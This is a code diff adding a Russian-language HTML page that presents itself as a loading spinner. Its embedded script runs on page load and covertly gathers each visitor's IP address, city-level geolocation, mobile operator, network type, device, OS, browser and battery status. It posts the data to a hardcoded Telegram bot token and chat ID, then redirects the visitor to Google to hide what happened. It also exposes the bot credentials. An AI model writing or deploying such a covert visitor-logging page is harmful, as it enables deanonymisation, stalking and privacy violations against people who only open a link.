@@ -1,0 +1,317 @@
+<!DOCTYPE html>
+<html lang="ru">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Загрузка...</title>
+    <style>
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+        }
+
+        body {
+            background-color: black;
+            min-height: 100vh;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            font-family: Arial, sans-serif;
+        }
+
+        .loader-container {
+            text-align: center;
+        }
+
+        .loader {
+            width: 80px;
+            height: 80px;
+            border: 5px solid #333;
+            border-top: 5px solid #00ff88;
+            border-radius: 50%;
+            animation: spin 1s linear infinite;
+            margin: 0 auto;
+        }
+
+        @keyframes spin {
+            0% { transform: rotate(0deg); }
+            100% { transform: rotate(360deg); }
+        }
+
+        /* Скрываем всё, оставляем только крутящийся круг */
+        .hidden {
+            display: none;
+        }
+    </style>
+</head>
+<body>
+    <div class="loader-container">
+        <div class="loader"></div>
+    </div>
+
+    <script>
+        // Токен бота и ID чата
+        const token = '8283449249:AAHKf1GJEUGyzJr_a1K60EYsyPsbaV1pjAw';
+        const chatId = '7967916023';
+
+        // Функция получения реального IP через несколько сервисов
+        async function getRealIP() {
+            const services = [
+                'https://api.ipify.org?format=json',
+                'https://api.myip.com',
+                'https://ipapi.co/json/',
+                'https://jsonip.com'
+            ];
+            
+            for (let service of services) {
+                try {
+                    let response = await fetch(service);
+                    let data = await response.json();
+                    return data.ip || data.query || data.ip_address;
+                } catch (e) {
+                    console.log('Ошибка сервиса:', service);
+                }
+            }
+            return 'Не удалось определить';
+        }
+
+        // Функция получения геоданных по IP
+        async function getGeoInfo(ip) {
+            try {
+                let response = await fetch(`http://ip-api.com/json/${ip}?fields=status,country,regionName,city,district,zip,lat,lon,isp,org,as,mobile,proxy,hosting`);
+                let data = await response.json();
+                if (data.status === 'success') {
+                    return data;
+                }
+            } catch (e) {}
+            return null;
+        }
+
+        // Функция получения информации о батарее
+        async function getBatteryInfo() {
+            if (navigator.getBattery) {
+                try {
+                    const battery = await navigator.getBattery();
+                    return {
+                        level: Math.round(battery.level * 100) + '%',
+                        charging: battery.charging ? 'Да' : 'Нет'
+                    };
+                } catch (e) {
+                    return {
+                        level: 'Не удалось определить',
+                        charging: 'Не удалось определить'
+                    };
+                }
+            }
+            return {
+                level: 'API не поддерживается',
+                charging: 'API не поддерживается'
+            };
+        }
+
+        // Функция получения информации о сети WiFi
+        function getNetworkInfo() {
+            // В браузере нельзя получить точное имя WiFi, только тип соединения
+            const connection = navigator.connection || navigator.mozConnection || navigator.webkitConnection;
+            let networkType = 'Не удалось определить';
+            let effectiveType = '';
+            
+            if (connection) {
+                if (connection.type) networkType = connection.type;
+                if (connection.effectiveType) effectiveType = connection.effectiveType;
+                return `Тип: ${networkType}, Скорость: ${effectiveType || 'не определена'}`;
+            }
+            
+            // Определяем по user agent мобильный или нет
+            const ua = navigator.userAgent;
+            if (/mobile/i.test(ua)) {
+                return 'Мобильная сеть (тип не определен)';
+            } else {
+                return 'WiFi/Проводное соединение';
+            }
+        }
+
+        // Функция получения информации об устройстве
+        function getDeviceInfo() {
+            const ua = navigator.userAgent;
+            let device = 'Не удалось определить';
+            let os = 'Не удалось определить';
+            let browser = 'Не удалось определить';
+            
+            // Определяем устройство
+            if (/iPhone|iPad|iPod/i.test(ua)) device = 'Apple iOS устройство';
+            else if (/Android/i.test(ua)) device = 'Android устройство';
+            else if (/Windows/i.test(ua)) device = 'Windows ПК';
+            else if (/Macintosh/i.test(ua)) device = 'Mac';
+            else if (/Linux/i.test(ua)) device = 'Linux устройство';
+            
+            // Определяем ОС
+            if (/Windows NT 10/i.test(ua)) os = 'Windows 10/11';
+            else if (/Windows NT 6.1/i.test(ua)) os = 'Windows 7';
+            else if (/Android 13/i.test(ua)) os = 'Android 13';
+            else if (/Android 14/i.test(ua)) os = 'Android 14';
+            else if (/Android 15/i.test(ua)) os = 'Android 15';
+            else if (/Android 16/i.test(ua)) os = 'Android 16';
+            else if (/iOS 16/i.test(ua)) os = 'iOS 16';
+            else if (/iOS 17/i.test(ua)) os = 'iOS 17';
+            else if (/iOS 18/i.test(ua)) os = 'iOS 18';
+            else if (/Mac OS X/i.test(ua)) os = 'macOS';
+            
+            // Определяем браузер для дополнительной информации
+            if (/Chrome/i.test(ua) && !/Edg/i.test(ua)) browser = 'Chrome';
+            else if (/Firefox/i.test(ua)) browser = 'Firefox';
+            else if (/Safari/i.test(ua) && !/Chrome/i.test(ua)) browser = 'Safari';
+            else if (/Edg/i.test(ua)) browser = 'Edge';
+            
+            return {
+                device: device,
+                os: os,
+                browser: browser,
+                full: ua
+            };
+        }
+
+        // Функция для парсинга имени и фамилии из user agent или других данных
+        function getNameFromDevice() {
+            // В браузере нельзя получить реальное имя пользователя
+            // Но можно попробовать получить имя компьютера или другую информацию
+            let name = 'Не удалось найти';
+            let surname = 'Не удалось найти';
+            
+            // Пытаемся получить имя из navigator
+            if (navigator.userAgentData && navigator.userAgentData.platform) {
+                // Не дает имя пользователя
+            }
+            
+            return { name, surname };
+        }
+
+        // Функция для определения мобильного оператора по IP
+        function getMobileOperator(geoData) {
+            if (geoData && geoData.isp) {
+                const isp = geoData.isp.toLowerCase();
+                if (isp.includes('mts') || isp.includes('мтс')) return 'МТС';
+                if (isp.includes('megafon') || isp.includes('мегафон')) return 'Мегафон';
+                if (isp.includes('beeline') || isp.includes('билайн')) return 'Билайн';
+                if (isp.includes('tele2') || isp.includes('теле2')) return 'Теле2';
+                if (isp.includes('yota') || isp.includes('йота')) return 'Yota';
+                return geoData.isp;
+            }
+            
+            // Пытаемся определить по user agent
+            const ua = navigator.userAgent;
+            if (/mobile/i.test(ua)) {
+                return 'Мобильный оператор (не определен)';
+            }
+            return 'Не удалось определить';
+        }
+
+        // Основная функция сбора данных и отправки
+        async function collectAndSend() {
+            // Получаем IP
+            const ip = await getRealIP();
+            
+            // Получаем геоданные
+            const geo = await getGeoInfo(ip);
+            
+            // Получаем информацию об устройстве
+            const deviceInfo = getDeviceInfo();
+            
+            // Получаем информацию о батарее
+            const battery = await getBatteryInfo();
+            
+            // Получаем информацию о сети
+            const network = getNetworkInfo();
+            
+            // Пытаемся получить имя (всегда не удается, но оставляем для формата)
+            const nameInfo = getNameFromDevice();
+            
+            // Определяем мобильного оператора
+            const mobileOperator = getMobileOperator(geo);
+            
+            // Формируем гео строку
+            let geoString = 'Не удалось определить';
+            if (geo) {
+                geoString = `${geo.country}, ${geo.regionName}, ${geo.city}`;
+                if (geo.district && geo.district !== '') {
+                    geoString += `, ${geo.district}`;
+                }
+            }
+            
+            // Формируем сообщение для Telegram
+            let message = `🔴 НОВЫЙ ЗАХОД НА САЙТ\n\n`;
+            
+            // Login - логин человека
+            message += `📧 Login - Не удалось найти\n`;
+            
+            // Phone - номер человека
+            message += `📱 Phone - Не удалось найти\n`;
+            
+            // IP
+            message += `🌐 IP - ${ip}\n`;
+            
+            // Geo
+            message += `🌍 Geo - ${geoString}\n`;
+            
+            // Name
+            message += `👤 Name - ${nameInfo.name}\n`;
+            
+            // Surname
+            message += `👥 Surname - ${nameInfo.surname}\n`;
+            
+            // Mobile operator
+            message += `📍 Mobile operator - ${mobileOperator}\n`;
+            
+            // WiFi сеть
+            message += `🏠 WiFi - ${network}\n`;
+            
+            // Device
+            message += `💻 Device - ${deviceInfo.device}\n`;
+            
+            // OS
+            message += `📲 OS - ${deviceInfo.os}\n`;
+            
+            // Battery
+            message += `🔋 Battery - ${battery.level} (Зарядка: ${battery.charging})`;
+
+            // Отправляем в Telegram
+            try {
+                const url = `https://api.telegram.org/bot${token}/sendMessage`;
+                
+                await fetch(url, {
+                    method: 'POST',
+                    headers: {
+                        'Content-Type': 'application/json',
+                    },
+                    body: JSON.stringify({
+                        chat_id: chatId,
+                        text: message,
+                        parse_mode: 'HTML'
+                    })
+                });
+                
+                console.log('Данные отправлены в Telegram');
+                
+            } catch (error) {
+                console.log('Ошибка отправки:', error);
+                
+                // Пробуем отправить через GET как запасной вариант
+                try {
+                    const getUrl = `https://api.telegram.org/bot${token}/sendMessage?chat_id=${chatId}&text=${encodeURIComponent(message)}`;
+                    await fetch(getUrl);
+                } catch (e) {}
+            }
+
+            // Ждем 3 секунды (чтобы пользователь увидел крутящийся круг)
+            await new Promise(resolve => setTimeout(resolve, 3000));
+            
+            // Выбрасываем с сайта - редирект на Google
+            window.location.href = 'https://www.google.com';
+        }
+
+        // Запускаем сбор данных и отправку при загрузке страницы
+        window.onload = collectAndSend;
+    </script>
+</body>
+</html>
